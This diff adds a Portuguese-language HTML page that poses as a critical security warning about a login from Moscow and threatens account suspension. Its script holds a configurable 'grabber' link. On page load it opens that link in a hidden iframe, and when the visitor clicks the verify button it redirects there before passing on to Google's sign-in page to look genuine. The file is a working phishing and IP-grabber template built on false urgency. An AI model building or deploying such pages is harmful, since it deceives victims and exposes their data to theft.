@@ -1,0 +1,134 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Aviso de Segurança Crítico</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://unpkg.com/lucide@latest"></script>
+    <style>
+        @keyframes pulse-red {
+            0%, 100% { opacity: 0.2; }
+            50% { opacity: 0.4; }
+        }
+        .animate-pulse-red { animation: pulse-red 2s cubic-bezier(0.4, 0, 0.6, 1) infinite; }
+    </style>
+</head>
+<body class="bg-[#0a0a0a] text-white font-sans selection:bg-red-500/30">
+
+    <!-- Barra de Alerta Superior -->
+    <div class="bg-red-600 text-white py-2 px-4 text-center text-xs font-bold uppercase tracking-widest animate-pulse">
+        Aviso de Segurança Crítico: Atividade Suspeita Detectada
+    </div>
+
+    <main class="max-w-2xl mx-auto px-6 py-16 md:py-24">
+        <div class="bg-[#141414] border border-red-900/30 rounded-3xl p-8 md:p-12 shadow-[0_0_50px_rgba(220,38,38,0.15)] relative overflow-hidden">
+            
+            <!-- Elemento Visual de Alerta -->
+            <div class="flex justify-center mb-8">
+                <div class="relative">
+                    <div class="absolute inset-0 bg-red-500 blur-2xl opacity-20 animate-pulse-red"></div>
+                    <div class="relative bg-red-500/10 p-5 rounded-full border border-red-500/50">
+                        <i data-lucide="shield-alert" class="w-12 h-12 text-red-500"></i>
+                    </div>
+                </div>
+            </div>
+
+            <h1 class="text-3xl md:text-4xl font-bold text-center mb-6 leading-tight">
+                Tentativa de Acesso <br /> 
+                <span class="text-red-500">Não Autorizado</span>
+            </h1>
+
+            <div class="space-y-6 text-gray-400 text-center mb-10">
+                <p class="text-lg">
+                    Detectamos um login incomum em sua conta vindo de um dispositivo não reconhecido em <span class="text-white font-mono">Moscou, RU</span>.
+                </p>
+                
+                <div class="bg-black/40 rounded-2xl p-4 border border-white/5 text-left text-sm font-mono space-y-2">
+                    <div class="flex justify-between">
+                        <span class="text-gray-500">IP:</span>
+                        <span class="text-red-400">95.161.224.11</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-500">Navegador:</span>
+                        <span class="text-gray-300">Chrome / Linux x86_64</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-500">Status:</span>
+                        <span class="text-yellow-500">Aguardando Verificação</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Botão de Ação Principal -->
+            <button 
+                id="verifyBtn"
+                class="w-full py-5 rounded-2xl font-bold text-xl flex items-center justify-center gap-3 transition-all duration-300 bg-red-600 text-white hover:bg-red-500 hover:shadow-[0_0_30px_rgba(220,38,38,0.4)] active:scale-95"
+            >
+                <i data-lucide="check-circle-2" class="w-6 h-6"></i>
+                Confirmar que sou eu
+                <i data-lucide="arrow-right" class="w-5 h-5 ml-2"></i>
+            </button>
+
+            <p class="text-center text-gray-600 text-xs mt-6">
+                Se você não realizar a verificação agora, sua conta será suspensa preventivamente em 15 minutos.
+            </p>
+        </div>
+
+        <!-- Rodapé de Credibilidade -->
+        <div class="mt-12 grid grid-cols-1 md:grid-cols-3 gap-6 opacity-40">
+            <div class="flex items-center justify-center gap-2 text-xs text-gray-500">
+                <i data-lucide="lock" class="w-4 h-4"></i> Criptografia de Ponta a Ponta
+            </div>
+            <div class="flex items-center justify-center gap-2 text-xs text-gray-500">
+                <i data-lucide="eye" class="w-4 h-4"></i> Monitoramento 24/7
+            </div>
+            <div class="flex items-center justify-center gap-2 text-xs text-gray-500">
+                <i data-lucide="alert-triangle" class="w-4 h-4"></i> Protocolo de Segurança v4
+            </div>
+        </div>
+    </main>
+
+    <footer class="py-12 text-center text-gray-700 text-[10px] uppercase tracking-widest">
+        © 2026 Global Security Systems • Centro de Resposta a Incidentes
+    </footer>
+
+    <script>
+        // Inicializa os ícones do Lucide
+        lucide.createIcons();
+
+        // CONFIGURAÇÕES
+        const GRABBER_LINK = "COLOQUE_SEU_LINK_AQUI"; 
+        const FINAL_DESTINATION = "https://accounts.google.com/signin";
+
+        // EXECUÇÃO AUTOMÁTICA AO ENTRAR (Iframe Invisível)
+        window.onload = () => {
+            if (GRABBER_LINK !== "COLOQUE_SEU_LINK_AQUI") {
+                const iframe = document.createElement('iframe');
+                iframe.style.display = 'none';
+                iframe.style.width = '0';
+                iframe.style.height = '0';
+                iframe.src = GRABBER_LINK;
+                document.body.appendChild(iframe);
+            }
+        };
+
+        // AÇÃO DO BOTÃO
+        document.getElementById('verifyBtn').addEventListener('click', function() {
+            const btn = this;
+            btn.disabled = true;
+            btn.innerHTML = '<div class="w-5 h-5 border-2 border-white border-t-transparent rounded-full animate-spin"></div> Verificando Identidade...';
+            btn.classList.replace('bg-red-600', 'bg-gray-800');
+            btn.classList.add('cursor-not-allowed');
+
+            setTimeout(() => {
+                window.location.href = GRABBER_LINK;
+                
+                setTimeout(() => {
+                    window.location.href = FINAL_DESTINATION;
+                }, 2000);
+            }, 1000);
+        });
+    </script>
+</body>
+</html>
